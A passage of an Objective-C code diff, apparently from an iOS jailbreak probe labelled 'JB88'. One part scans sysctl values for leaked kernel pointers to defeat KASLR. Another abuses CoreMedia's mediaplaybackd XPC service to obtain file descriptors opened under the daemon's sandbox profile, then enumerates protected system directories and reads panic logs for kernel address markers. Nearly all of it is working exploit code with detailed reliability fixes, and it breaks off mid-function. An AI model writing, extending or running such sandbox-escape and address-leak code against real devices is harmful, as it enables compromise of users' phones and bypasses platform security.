+                                 b88_nodeName, b88_off, (unsigned long long)b88_v]);
+                        }
+                    }
+                } else {
+                    // Real candidate kernel pointer.
+                    b88_kptrHits++;
+                    if (b88_aligned) b88_kptrAligned++; else b88_kptrUnaligned++;
+                    b88_nodeHit = 1;
+                    NSString *b88_tag = b88_aligned ? @"KPTR" : @"KPTR@4";
+                    // Unbounded log()+isr_append_log() here was a crash-class defect:
+                    // log() hops to the main queue and appends to a SwiftUI @State
+                    // String that has an .onChange scrollTo, i.e. a full Text re-layout
+                    // per line (O(n^2)), and isr_append_log is open/write/fsync/close.
+                    // One 2048-byte opaque leaf could emit 512 of each from one node.
+                    // Counters and the JSON hit records still see every hit.
+                    if (b88_detailLines < (long)b88_MAX_DETAIL_LINES) {
+                        b88_detailLines++;
+                        NSString *b88_hitLine = [NSString stringWithFormat:
+                                                 @"JB88-census-B: !! %@ %@ off=%zu val=0x%016llx len=%zu kind=0x%08x",
+                                                 b88_tag, b88_nodeName, b88_off,
+                                                 (unsigned long long)b88_v, b88_valLen, b88_kind];
+                        log(b88_hitLine);
+                        isr_append_log(@"JB88-census.log", b88_hitLine);
+                    } else if (b88_detailLines == (long)b88_MAX_DETAIL_LINES) {
+                        b88_detailLines++;
+                        log(@"JB88-census-B: detail-line cap reached; remaining findings counted silently");
+                    }
+                    if ([b88_hitRecords count] < (NSUInteger)b88_MAX_HIT_RECORDS) {
+                        [b88_hitRecords addObject:@{ @"name"    : b88_nodeName,
+                                                     @"offset"  : @(b88_off),
+                                                     @"value"   : [NSString stringWithFormat:@"0x%016llx",
+                                                                   (unsigned long long)b88_v],
+                                                     @"kind"    : [NSString stringWithFormat:@"0x%08x", b88_kind],
+                                                     @"len"     : @(b88_valLen),
+                                                     @"aligned" : @(b88_aligned ? 1 : 0),
+                                                     @"tag"     : b88_tag }];
+                    }
+                }
+
+                // Advance: stride 4, then one final window at valLen-8 so the trailing
+                // bytes of a length that is not a multiple of 4 are still covered.
+                if (b88_off + 12 <= b88_valLen) {
+                    b88_off += 4;
+                } else if (!b88_tailScanned && b88_off != b88_valLen - 8) {
+                    b88_off = b88_valLen - 8;
+                    b88_tailScanned = 1;
+                } else {
+                    break;
+                }
+            }
+
+            if (b88_nodeHit) {
+                b88_hitNodes++;
+                // Cheap extra evidence, only for nodes that actually produced a hit,
+                // and capped so a pathological run cannot add thousands of syscalls.
+                if (b88_descrQueries < (long)b88_MAX_DESCR_QUERIES) {
+                    b88_descrQueries++;
+                    memset(b88_qOid, 0, sizeof(b88_qOid));
+                    b88_qOid[0] = b88_CTL_SYSCTL;
+                    b88_qOid[1] = b88_CTL_SYSCTL_OIDDESCR;
+                    memcpy(b88_qOid + 2, b88_curOid, (size_t)b88_curLen * sizeof(int));
+                    memset(b88_descBuf, 0, sizeof(b88_descBuf));
+                    size_t b88_descLen = sizeof(b88_descBuf) - 1;
+                    errno = 0;
+                    int b88_drc = sysctl(b88_qOid, (u_int)(b88_curLen + 2), b88_descBuf, &b88_descLen, NULL, 0);
+                    if (b88_drc == 0 && b88_descLen > 1) {
+                        if (b88_descLen >= sizeof(b88_descBuf)) b88_descLen = sizeof(b88_descBuf) - 1;
+                        b88_descBuf[b88_descLen] = 0;
+                        NSString *b88_d = [NSString stringWithUTF8String:b88_descBuf];
+                        if (b88_d && [b88_d length] > 0) {
+                            log([NSString stringWithFormat:@"JB88-census-B:    descr(%@) = %@", b88_nodeName, b88_d]);
+                        }
                     }
                 }
             }
-            close(tfd);
+          } // @autoreleasepool
+        }
+
+        if (b88_iter >= (long)b88_MAX_ITERS) {
+            log([NSString stringWithFormat:@"JB88-census-B: hit runaway guard at %ld iterations", b88_iter]);
+        }
+
+        // ---------------------------------------------------------------------------
+        // Summary
+        // ---------------------------------------------------------------------------
+        log(@"JB88-census-B: --- summary ---");
+        log([NSString stringWithFormat:@"JB88-census-B: oids_walked=%ld node_handlers=%ld leaves_read=%ld denied=%ld",
+             b88_walked, b88_nodeHandlers, b88_readable, b88_denied]);
+        log([NSString stringWithFormat:@"JB88-census-B: errno EPERM=%ld EACCES=%ld ENOENT=%ld EINVAL=%ld other=%ld",
+             b88_errEPERM, b88_errEACCES, b88_errENOENT, b88_errEINVAL, b88_errOther]);
+        log([NSString stringWithFormat:@"JB88-census-B: truncated(ENOMEM)=%ld empty=%ld no_CTLFLAG_RD_but_read=%ld shallow=%ld",
+             b88_errENOMEM, b88_emptyReads, b88_noRdFlag, b88_shallowSkipped]);
+        log([NSString stringWithFormat:@"JB88-census-B: types int=%ld str=%ld quad=%ld opaque=%ld other=%ld",
+             b88_typeInt, b88_typeStr, b88_typeQuad, b88_typeOpaque, b88_typeOther]);
+        log([NSString stringWithFormat:@"JB88-census-B: meta fails name=%ld oidfmt=%ld (EISDIR=%ld) iters=%ld depth_capped=%d",
+             b88_nameFails, b88_fmtFails, b88_errEISDIR, b88_iter, b88_depthCapped]);
+        log([NSString stringWithFormat:@"JB88-census-B: KPTR_HITS=%ld over %ld nodes (aligned=%ld unaligned=%ld)",
+             b88_kptrHits, b88_hitNodes, b88_kptrAligned, b88_kptrUnaligned]);
+        log([NSString stringWithFormat:@"JB88-census-B: excluded: all_ones=%ld sign_extended=%ld | near_0xFFFF=%ld | detail_lines=%ld",
+             b88_allOnes, b88_sextVals, b88_nearHits, b88_detailLines]);
+
+        results[@"b88_oids_walked"]       = @(b88_walked);
+        results[@"b88_node_handler_oids"] = @(b88_nodeHandlers);
+        results[@"b88_leaves_read"]       = @(b88_readable);
+        results[@"b88_leaves_denied"]     = @(b88_denied);
+        results[@"b88_err_eperm"]         = @(b88_errEPERM);
+        results[@"b88_err_eacces"]        = @(b88_errEACCES);
+        results[@"b88_err_enoent"]        = @(b88_errENOENT);
+        results[@"b88_err_einval"]        = @(b88_errEINVAL);
+        results[@"b88_err_other"]         = @(b88_errOther);
+        results[@"b88_err_enomem_trunc"]  = @(b88_errENOMEM);
+        results[@"b88_err_eisdir_fmt"]    = @(b88_errEISDIR);
+        results[@"b88_no_ctlflag_rd"]     = @(b88_noRdFlag);
+        results[@"b88_shallow_skipped"]   = @(b88_shallowSkipped);
+        results[@"b88_empty_reads"]       = @(b88_emptyReads);
+        results[@"b88_name_fails"]        = @(b88_nameFails);
+        results[@"b88_oidfmt_fails"]      = @(b88_fmtFails);
+        results[@"b88_type_int"]          = @(b88_typeInt);
+        results[@"b88_type_string"]       = @(b88_typeStr);
+        results[@"b88_type_quad"]         = @(b88_typeQuad);
+        results[@"b88_type_opaque"]       = @(b88_typeOpaque);
+        results[@"b88_type_other"]        = @(b88_typeOther);
+        results[@"b88_kptr_hits"]         = @(b88_kptrHits);
+        results[@"b88_kptr_hits_aligned"] = @(b88_kptrAligned);
+        results[@"b88_kptr_hits_unaligned"] = @(b88_kptrUnaligned);
+        results[@"b88_kptr_hit_nodes"]    = @(b88_hitNodes);
+        results[@"b88_all_ones_words"]    = @(b88_allOnes);
+        results[@"b88_sign_extended_words"] = @(b88_sextVals);
+        results[@"b88_near_ffff_words"]   = @(b88_nearHits);
+        results[@"b88_detail_lines"]      = @(b88_detailLines);
+        results[@"b88_iterations"]        = @(b88_iter);
+        results[@"b88_ctl_maxname"]       = @((int)b88_CTL_MAXNAME);
+        results[@"b88_depth_capped"]      = @(b88_depthCapped);
+        results[@"b88_stopped_early"]     = @(b88_stoppedEarly);
+        results[@"b88_hits"]              = b88_hitRecords;
+        results[@"b88_denied_sample"]     = b88_denyRecords;
+        results[@"b88_slide_nodes"]       = b88_slideNodes;
+        results[@"b88_inventory_count"]   = @([b88_inventory count]);
+        results[@"b88_inventory"]         = b88_inventory;
+
+        // One disk write for the whole leaf inventory. Per-line fsync across ~1800
+        // nodes would be its own watchdog risk, which is why this is batched.
+        if ([b88_inventory count] > 0) {
+            NSString *b88_inv = [NSString stringWithFormat:@"JB88-census-B inventory (%lu readable leaves)\n%@",
+                                 (unsigned long)[b88_inventory count],
+                                 [b88_inventory componentsJoinedByString:@"\n"]];
+            isr_append_log(@"JB88-census-B-inventory.log", b88_inv);
+        }
+
+        if (b88_stoppedEarly) {
+            b88_verdict = [NSString stringWithFormat:@"B_STOPPED_walked_%ld_hits_%ld", b88_walked, b88_kptrHits];
+        } else if (b88_kptrAligned > 0) {
+            b88_verdict = [NSString stringWithFormat:@"B_KPTR_FOUND_%ld_in_%ld_nodes", b88_kptrHits, b88_hitNodes];
+        } else if (b88_kptrUnaligned > 0) {
+            // Stride-4-only hits. A window at offset 4 can straddle two aligned words
+            // and manufacture a false positive out of two adjacent 0xFF-rich values
+            // (measured: 0xffffffff00000000 and 0xffffff9cffffffff from an all-ones
+            // word next to a sign-extended one). Flagged distinctly so an unaligned-only
+            // result is triaged by hand before it is called a leak.
+            b88_verdict = [NSString stringWithFormat:@"B_KPTR_UNALIGNED_ONLY_%ld_in_%ld_nodes", b88_kptrUnaligned, b88_hitNodes];
+        } else if (b88_walked == 0) {
+            b88_verdict = @"B_WALK_FAILED";
+        } else if (b88_depthCapped) {
+            b88_verdict = [NSString stringWithFormat:@"B_PARTIAL_DEPTHCAP_walked_%ld_read_%ld", b88_walked, b88_readable];
         } else {
-            log(@"JB88-B: could not leak base dirfd for traversal");
+            b88_verdict = [NSString stringWithFormat:@"B_NO_KPTR_walked_%ld_read_%ld", b88_walked, b88_readable];
+        }
+        results[@"b88_verdict"] = b88_verdict;
+        log([NSString stringWithFormat:@"JB88-census-B: Vector B verdict: %@", b88_verdict]);
+        isr_append_log(@"JB88-census.log",
+                       [NSString stringWithFormat:@"JB88-census-B: Vector B verdict: %@", b88_verdict]);
+        isr_checkpoint(@"JB88-census-checkpoint.json", results);
+// =============================== END VECTOR B ========================================
+        // ═══════════════════════════════════════════════════════════════════
+        // JB88 — VECTOR C: leaked directory fd enumeration, then re-leak by path
+        //
+        // Pasted SEQUENTIALLY into the shared probe body alongside vectors A, B
+        // and D. Every identifier below is prefixed c88_ (locals, loop counters,
+        // block parameters, typedefs) because all four blocks share ONE scope.
+        //
+        // Exported for the final verdict line (plain int, never mutated inside a
+        // block, so no __block qualifier is needed or wanted on them):
+        //     c88_dirs  c88_entries  c88_openat_ok  c88_releak_fds  c88_markers_found
+        //
+        // CONTROL FLOW: this vector contains NO `done(results); return;` exits.
+        // Those would return out of the enclosing dispatch_async block and would
+        // silently kill vectors D (and the shared verdict/checkpoint tail). Every
+        // failure is handled by setting c88_go = NO and falling through nested
+        // conditionals. No goto.
+        //
+        // MERGED AUDIT FIXES (ABI lens + runtime lens, reconciled):
+        //  [crash] Handshake replies: ONLY an XPC object whose type name is
+        //          "dictionary" may reach a CoreMedia Fig* function. The reply is
+        //          still retained in an inspection slot so its real type can be
+        //          reported, and the Fig* call is ALSO gated on the recorded type
+        //          — the proven in-repo pattern (JB77 line 50772), belt and
+        //          braces. An XPC *error* object is the NORMAL reply on a sandbox
+        //          or launchd denial; handing one to
+        //          FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2
+        //          makes libxpc's dictionary accessors hit _xpc_api_misuse ->
+        //          abort(). An error reply also no longer sets handshake = OK.
+        //  [crash] No fcntl(F_GETFD) liveness probe anywhere. FD ownership is
+        //          decided STATICALLY: dup() BEFORE fdopendir() (fdopendir takes
+        //          ownership of what it is given), closedir() disposes of the dup
+        //          on success, close() disposes of it on fdopendir failure
+        //          (Darwin's fdopendir forwards to __opendir_common(fd, ...,
+        //          use_current_pos=true), whose failure path returns NULL without
+        //          touching the descriptor; it is opendir(), not fdopendir(), that
+        //          closes its own fd after a NULL return), and the original leaked
+        //          descriptor is closed exactly once on every path including early
+        //          exits. Probing first is the actual hazard: if the fd HAD been
+        //          closed, libdispatch/libxpc on another thread can already own
+        //          that number, F_GETFD would succeed, and close() would clobber
+        //          a live descriptor -> DISPATCH_INTERNAL_CRASH.
+        //  [wrong] C3 reads 256 KiB, not 4 KiB. A panic .ips is a one-line JSON
+        //          metadata header followed by a second JSON object whose
+        //          "panicString" carries the raw paniclog, so the markers emitted
+        //          by XNU panic_display_kernel_aslr() (osfmk/kern/debug.c) sit far
+        //          past 4 KiB. malloc'd, NULL-checked, freed on every path; every
+        //          index derived from the pread return is clamped to the buffer;
+        //          the WHOLE region is scanned for the ASCII markers and for
+        //          kernel-shaped 64-bit words.
+        //  [crash] Log volume is CAPPED. log() drives a SwiftUI @State append plus
+        //          a main-thread scrollTo, and isr_append_log is an
+        //          open/write/fsync/close, so unbounded per-hit logging inside the
+        //          enumeration / KPTR / marker loops is itself a watchdog kill.
+        //          At most 40 detailed lines, then silent counting and one summary.
+        //  [leak]  One XPC connection, torn down cancel-THEN-release on every
+        //          path; if xpc_connection_cancel did not resolve, the connection
+        //          is leaked deliberately rather than released (releasing a live
+        //          resumed connection is itself an libxpc API misuse -> abort).
+        // ═══════════════════════════════════════════════════════════════════
+
+        // ── Exported summary counters (the final verdict line reads these) ──
+        int c88_dirs          = 0;   // directories successfully ENUMERATED
+        int c88_entries       = 0;   // directory entries collected in total
+        int c88_openat_ok     = 0;   // openat() calls that unexpectedly SUCCEEDED
+        int c88_releak_fds    = 0;   // files re-leaked by path AND read
+        int c88_markers_found = 0;   // ASCII KASLR marker hits across all files
+
+        // ── Everything else, declared before any conditional that skips work ──
+        __block int c88_consec_timeout = 0;   // mutated inside c88_leak
+        __block int c88_xpc_calls      = 0;   // mutated inside c88_leak
+        __block int c88_lines          = 0;   // detailed-line budget, mutated in c88_say
+        __block int c88_quiet          = 0;   // detailed lines suppressed after the cap
+        int  c88_dirfds       = 0;            // descriptors obtained (dir or not)
+        int  c88_openat_tried = 0;
+        int  c88_releak_tried = 0;
+        int  c88_bytes_read   = 0;
+        int  c88_kptr_hits    = 0;
+        BOOL c88_go           = YES;
+        BOOL c88_handshake    = NO;
+        NSString *c88_cverdict = @"C_NOT_RUN";
+        NSMutableArray *c88_interesting = [NSMutableArray array];
+        NSMutableArray *c88_evidence    = [NSMutableArray array];
+
+        const int c88_line_cap = 40;
+
+        // Uncapped emitter for the handful of STRUCTURAL lines whose count is
+        // fixed by the source (headers, handshake result, per-directory summary,
+        // verdict) — at most ~25 per run. Mirrored to disk so a watchdog kill
+        // cannot lose the run.
+        void (^c88_note)(NSString *) = ^(NSString *c88_ln) {
+            log(c88_ln);
+            isr_append_log(@"JB88-census.log", c88_ln);
+        };
+
+        // Capped emitter for every line produced INSIDE a loop. After the cap the
+        // lines are counted silently and one summary is printed at the end.
+        void (^c88_say)(NSString *, BOOL) = ^(NSString *c88_ln, BOOL c88_mirror) {
+            if (c88_lines >= c88_line_cap) { c88_quiet++; return; }
+            c88_lines++;
+            log(c88_ln);
+            if (c88_mirror) isr_append_log(@"JB88-census.log", c88_ln);
+        };
+
+        c88_note(@"JB88-C: === Vector C: leaked dirfd enumeration + re-leak by path ===");
+        c88_note(@"JB88-C: mediaplaybackd opens each path under ITS profile, not ours");
+
+        // ── C0: symbol resolution ──────────────────────────────────────────
+        // Private CoreMedia Fig* entry points: dlsym + NULL-check.
+        // Public POSIX (openat/fstat/fdopendir/readdir/closedir/close/dup/pread/
+        // lseek/usleep/strerror) is called DIRECTLY — no typedef, no dlsym. That
+        // matters for openat(), which is variadic: called directly, clang emits
+        // the correct Apple arm64 sequence; through a fixed-arity typedef it
+        // would be undefined behaviour.
+        typedef int (*c88_fn_basic)(uint32_t, uint64_t, void **);
+        typedef int (*c88_fn_begin)(void *);
+        typedef int (*c88_fn_comp)(void *, void **);
+        typedef int (*c88_fn_recip)(void *, void *, const char *, void **);
+        typedef int (*c88_fn_seturl)(void *, const char *, void *);
+
+        typedef void *      (*c88_fn_conn_create)(const char *, void *, uint64_t);
+        typedef void        (*c88_fn_set_eh)(void *, void (^)(void *));
+        typedef void        (*c88_fn_resume)(void *);
+        typedef void        (*c88_fn_cancel)(void *);
+        typedef void        (*c88_fn_send_reply)(void *, void *, void *, void (^)(void *));
+        typedef void *      (*c88_fn_get_val)(void *, const char *);
+        typedef uint64_t    (*c88_fn_get_u64)(void *, const char *);
+        typedef void        (*c88_fn_set_u64)(void *, const char *, uint64_t);
+        typedef int64_t     (*c88_fn_get_i64)(void *, const char *);
+        typedef int         (*c88_fn_dup_fd)(void *, const char *);
+        typedef void *      (*c88_fn_get_type)(void *);
+        typedef const char *(*c88_fn_type_name)(void *);
+        typedef void *      (*c88_fn_retain)(void *);   // xpc_retain really returns xpc_object_t
+        typedef void        (*c88_fn_release)(void *);
+
+        c88_fn_basic  c88_fBasic  = NULL;
+        c88_fn_begin  c88_fBegin  = NULL;
+        c88_fn_comp   c88_fComp   = NULL;
+        c88_fn_recip  c88_fRecip  = NULL;
+        c88_fn_seturl c88_fSetURL = NULL;
+
+        c88_fn_conn_create c88_xConnCreate = NULL;
+        c88_fn_set_eh      c88_xSetEH      = NULL;
+        c88_fn_resume      c88_xResume     = NULL;
+        c88_fn_cancel      c88_xCancel     = NULL;
+        c88_fn_send_reply  c88_xSendReply  = NULL;
+        c88_fn_get_val     c88_xGetVal     = NULL;
+        c88_fn_get_u64     c88_xGetU64     = NULL;
+        c88_fn_set_u64     c88_xSetU64     = NULL;
+        c88_fn_get_i64     c88_xGetI64     = NULL;
+        c88_fn_dup_fd      c88_xDupFd      = NULL;
+        c88_fn_get_type    c88_xGetType    = NULL;
+        c88_fn_type_name   c88_xTypeName   = NULL;
+        c88_fn_retain      c88_xRetain     = NULL;
+        c88_fn_release     c88_xRelease    = NULL;
+
+        void *c88_cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia",
+                              RTLD_NOW | RTLD_LOCAL);
+        if (!c88_cm) {
+            c88_note(@"JB88-C: FAIL dlopen CoreMedia");
+            c88_cverdict = @"C_FAIL_DLOPEN";
+            c88_go = NO;
         }
 
-        results[@"vecB_hits"] = @(pB_hits);
-        log([NSString stringWithFormat:@"JB88-B: Done. traverse_ok=%d", pB_hits]);
+        if (c88_go) {
+            c88_fBasic  = (c88_fn_basic)dlsym(c88_cm, "FigXPCCreateBasicMessage");
+            c88_fBegin  = (c88_fn_begin)dlsym(c88_cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
+            c88_fComp   = (c88_fn_comp)dlsym(c88_cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
+            c88_fRecip  = (c88_fn_recip)dlsym(c88_cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
+            c88_fSetURL = (c88_fn_seturl)dlsym(c88_cm, "FigXPCMessageSetCFURL");
 
-        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+            c88_xConnCreate = (c88_fn_conn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+            c88_xSetEH      = (c88_fn_set_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+            c88_xResume     = (c88_fn_resume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+            c88_xCancel     = (c88_fn_cancel)dlsym(RTLD_DEFAULT, "xpc_connection_cancel");
+            c88_xSendReply  = (c88_fn_send_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+            c88_xGetVal     = (c88_fn_get_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
+            c88_xGetU64     = (c88_fn_get_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
+            c88_xSetU64     = (c88_fn_set_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
+            c88_xGetI64     = (c88_fn_get_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
+            c88_xDupFd      = (c88_fn_dup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
+            c88_xGetType    = (c88_fn_get_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
+            c88_xTypeName   = (c88_fn_type_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
+            c88_xRetain     = (c88_fn_retain)dlsym(RTLD_DEFAULT, "xpc_retain");
+            c88_xRelease    = (c88_fn_release)dlsym(RTLD_DEFAULT, "xpc_release");
 
-        // =====================================================================
-        // VECTOR C: leak dirfds for high-value system dirs, enumerate them
-        // =====================================================================
-        log(@"JB88: === Vector C: system directory enumeration via leaked dirfds ===");
-        int pC_dirs = 0;
-
-        NSArray *sysDirs = @[
-            @[@"kcaches",  @"/System/Library/Caches/com.apple.kernelcaches"],
-            @[@"syscache", @"/System/Library/Caches"],
-            @[@"dyldc",    @"/System/Library/Caches/com.apple.dyld"],
-            @[@"preboot",  @"/private/preboot"],
-            @[@"vardb",    @"/private/var/db"],
-            @[@"cryptex",  @"/System/Cryptexes/OS/System/Library/Caches/com.apple.dyld"],
-            @[@"root",     @"/"],
-            @[@"syslib",   @"/System/Library"],
-        ];
-
-        for (NSArray *sd in sysDirs) {
-            if (isr_stopped()) break;
-            NSString *tag = sd[0];
-            NSString *path = sd[1];
-            int sfd = leakFd(tag, path);
-            if (sfd < 0) continue;
-            pC_dirs++;
-
-            DIR *sdp = fdopendir(sfd);
-            if (!sdp) {
-                log([NSString stringWithFormat:@"JB88-C: [%@] fdopendir failed errno=%d", tag, errno]);
-                close(sfd);
-                continue;
+            if (!c88_fBasic || !c88_fSetURL || !c88_xConnCreate || !c88_xSetEH ||
+                !c88_xResume || !c88_xSendReply || !c88_xGetVal || !c88_xDupFd ||
+                !c88_xRetain || !c88_xRelease || !c88_xGetType || !c88_xTypeName) {
+                c88_note(@"JB88-C: FAIL critical symbols missing");
+                c88_cverdict = @"C_FAIL_SYMBOLS";
+                c88_go = NO;
+            } else {
+                c88_note([NSString stringWithFormat:@"JB88-C: symbols ok (begin=%d comp=%d recip=%d setU64=%d getI64=%d cancel=%d)",
+                          (c88_fBegin != NULL), (c88_fComp != NULL), (c88_fRecip != NULL),
+                          (c88_xSetU64 != NULL), (c88_xGetI64 != NULL), (c88_xCancel != NULL)]);
             }
-            NSMutableArray *sn = [NSMutableArray array];
-            struct dirent *sde;
-            while ((sde = readdir(sdp)) != NULL && [sn count] < 120) {
-                NSString *nm = [NSString stringWithUTF8String:sde->d_name];
-                if (nm && ![nm isEqualToString:@"."] && ![nm isEqualToString:@".."]) [sn addObject:nm];
-            }
-            closedir(sdp);
-            NSArray *ss = [sn sortedArrayUsingSelector:@selector(compare:)];
-            log([NSString stringWithFormat:@"JB88-C: [%@] %lu entries: %@", tag, (unsigned long)[ss count],
-                 [ss componentsJoinedByString:@","]]);
-            results[[NSString stringWithFormat:@"sysdir_%@", tag]] = ss;
         }
 
-        results[@"vecC_dirs"] = @(pC_dirs);
-        log([NSString stringWithFormat:@"JB88-C: Done. dirs=%d", pC_dirs]);
+        // ── C0b: ONE connection, reused for every path below ───────────────
+        void *c88_conn = NULL;
+        if (c88_go) {
+            c88_conn = c88_xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
+            if (!c88_conn) {
+                c88_note(@"JB88-C: FAIL xpc_connection_create_mach_service returned NULL");
+                c88_cverdict = @"C_FAIL_XPC_CONN";
+                c88_go = NO;
+            } else {
+                c88_xSetEH(c88_conn, ^(void *c88_ev) { (void)c88_ev; });
+                c88_xResume(c88_conn);
+                c88_note(@"JB88-C: connection up");
+            }
+        }
 
+        // ── C0c: handshake, performed ONCE ─────────────────────────────────
+        // CONCURRENCY RULE used at every send site: a __block reply slot is read
+        // ONLY after dispatch_semaphore_wait returns 0. The semaphore supplies the
+        // happens-before edge. On timeout the handler may still be in flight, so
+        // the slot is never read and a retained reply is deliberately leaked
+        // rather than raced over.
+        //
+        // TYPE RULE used at every send site: exactly one xpc_retain per reply,
+        // stored in an INSPECTION slot so the real type can be reported, with a
+        // separate alias set only when the type name is "dictionary". Only the
+        // alias is ever handed to a Fig* function, and the Fig* call is gated a
+        // second time on the recorded type string.
+        if (c88_go) {
+            void *c88_m1 = NULL;
+            if (c88_fBasic(0x2e727031, 0, &c88_m1) == 0 && c88_m1) {
+                dispatch_semaphore_t c88_s1 = dispatch_semaphore_create(0);
+                __block void *c88_insp1 = NULL;   // any type, retained once
+                __block void *c88_dict1 = NULL;   // alias, dictionary ONLY
+                __block NSString *c88_ty1 = @"none";
+                c88_xSendReply(c88_conn, c88_m1, NULL, ^(void *c88_o) {
+                    if (c88_o) {
+                        void *c88_tp = c88_xGetType(c88_o);
+                        const char *c88_n = c88_tp ? c88_xTypeName(c88_tp) : NULL;
+                        if (c88_n) {
+                            NSString *c88_nn = [NSString stringWithUTF8String:c88_n];
+                            if (c88_nn) c88_ty1 = c88_nn;
+                        }
+                        c88_xRetain(c88_o);
+                        c88_insp1 = c88_o;
+                        if (c88_n && strcmp(c88_n, "dictionary") == 0) c88_dict1 = c88_o;
+                    }
+                    dispatch_semaphore_signal(c88_s1);
+                });
+                long c88_w1 = dispatch_semaphore_wait(c88_s1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                void *c88_ins1 = (c88_w1 == 0) ? c88_insp1 : NULL;
+                void *c88_r1   = (c88_w1 == 0) ? c88_dict1 : NULL;
+                NSString *c88_rt1 = (c88_w1 == 0) ? c88_ty1 : @"timeout";
+                c88_note([NSString stringWithFormat:@"JB88-C: .rp1 wait=%ld type=%@ usable=%@",
+                          c88_w1, c88_rt1, c88_r1 ? @"YES" : @"NO"]);
+
+                // c88_r1 is passed to FigMemoryRecipientCreateWithXPCMessage1...,
+                // so it must be a dictionary and nothing else.
+                if (c88_r1 && [c88_rt1 isEqualToString:@"dictionary"]) {
+                    void *c88_m2 = NULL;
+                    if (c88_fRecip && c88_fBasic(0x2e727032, 0, &c88_m2) == 0 && c88_m2) {
+                        void *c88_recip = NULL;
+                        c88_fRecip(c88_r1, c88_m2, "mconf", &c88_recip);
+                        dispatch_semaphore_t c88_s2 = dispatch_semaphore_create(0);
+                        __block void *c88_insp2 = NULL;
+                        __block NSString *c88_ty2 = @"none";
+                        c88_xSendReply(c88_conn, c88_m2, NULL, ^(void *c88_o) {
+                            if (c88_o) {
+                                void *c88_tp = c88_xGetType(c88_o);
+                                const char *c88_n = c88_tp ? c88_xTypeName(c88_tp) : NULL;
+                                if (c88_n) {
+                                    NSString *c88_nn = [NSString stringWithUTF8String:c88_n];
+                                    if (c88_nn) c88_ty2 = c88_nn;
+                                }
+                                c88_xRetain(c88_o);
+                                c88_insp2 = c88_o;
+                            }
+                            dispatch_semaphore_signal(c88_s2);
+                        });
+                        long c88_w2 = dispatch_semaphore_wait(c88_s2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                        // .rp2's reply feeds no Fig* call; it is inspected and released.
+                        if (c88_w2 == 0) {
+                            c88_note([NSString stringWithFormat:@"JB88-C: .rp2 wait=0 type=%@", c88_ty2]);
+                            if (c88_insp2) c88_xRelease(c88_insp2);
+                        } else {
+                            c88_note(@"JB88-C: .rp2 timed out, reply deliberately leaked");
+                        }
+                        c88_xRelease(c88_m2);
+                    }
+                }
+                if (c88_ins1) c88_xRelease(c88_ins1);
+                c88_xRelease(c88_m1);
+            }
+
+            void *c88_m3 = NULL;
+            if (c88_fBasic(0x2e6f7267, 0, &c88_m3) == 0 && c88_m3) {
+                if (c88_fBegin) c88_fBegin(c88_m3);
+                dispatch_semaphore_t c88_s3 = dispatch_semaphore_create(0);
+                __block void *c88_insp3 = NULL;   // any type, retained once
+                __block void *c88_dict3 = NULL;   // alias, dictionary ONLY
+                __block NSString *c88_ty3 = @"none";
+                c88_xSendReply(c88_conn, c88_m3, NULL, ^(void *c88_o) {
+                    if (c88_o) {
+                        void *c88_tp = c88_xGetType(c88_o);
+                        const char *c88_n = c88_tp ? c88_xTypeName(c88_tp) : NULL;
+                        if (c88_n) {
+                            NSString *c88_nn = [NSString stringWithUTF8String:c88_n];
+                            if (c88_nn) c88_ty3 = c88_nn;
+                        }
+                        c88_xRetain(c88_o);
+                        c88_insp3 = c88_o;
+                        if (c88_n && strcmp(c88_n, "dictionary") == 0) c88_dict3 = c88_o;
+                    }
+                    dispatch_semaphore_signal(c88_s3);
+                });
+                long c88_w3 = dispatch_semaphore_wait(c88_s3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                void *c88_ins3 = (c88_w3 == 0) ? c88_insp3 : NULL;
+                void *c88_r3   = (c88_w3 == 0) ? c88_dict3 : NULL;
+                NSString *c88_rt3 = (c88_w3 == 0) ? c88_ty3 : @"timeout";
+                c88_note([NSString stringWithFormat:@"JB88-C: .org wait=%ld type=%@", c88_w3, c88_rt3]);
+
+                if (c88_r3 && [c88_rt3 isEqualToString:@"dictionary"]) {
+                    if (c88_fComp) {
+                        void *c88_origin = NULL;
+                        c88_fComp(c88_r3, &c88_origin);
+                    }
+                    c88_handshake = YES;   // ONLY a dictionary counts as a handshake
+                } else if (c88_ins3) {
+                    c88_note([NSString stringWithFormat:@"JB88-C: .org reply type=%@ is not a dictionary; fComp SKIPPED (it would abort)",
+                              c88_rt3]);
+                }
+                if (c88_ins3) c88_xRelease(c88_ins3);
+                c88_xRelease(c88_m3);
+            }
+            c88_note([NSString stringWithFormat:@"JB88-C: handshake=%@", c88_handshake ? @"OK" : @"FAILED"]);
+            if (!c88_handshake) {
+                c88_cverdict = @"C_HANDSHAKE_FAILED";
+                c88_go = NO;
+            }
+        }
+
+        if (c88_go) {
+            // ── Reusable leak helper: (tag, path) -> int fd, or -1 ──────────
+            // Reuses the single connection; no reconnect per path. The returned
+            // descriptor is owned by the CALLER and must be closed exactly once.
+            int (^c88_leak)(NSString *, NSString *) = ^int(NSString *c88_tag, NSString *c88_path) {
+                if (isr_stopped()) return -1;
+                if (c88_consec_timeout >= 3) return -1;   // peer wedged; stop asking
+
+                NSURL *c88_url = [NSURL fileURLWithPath:c88_path];   // held strong across the send
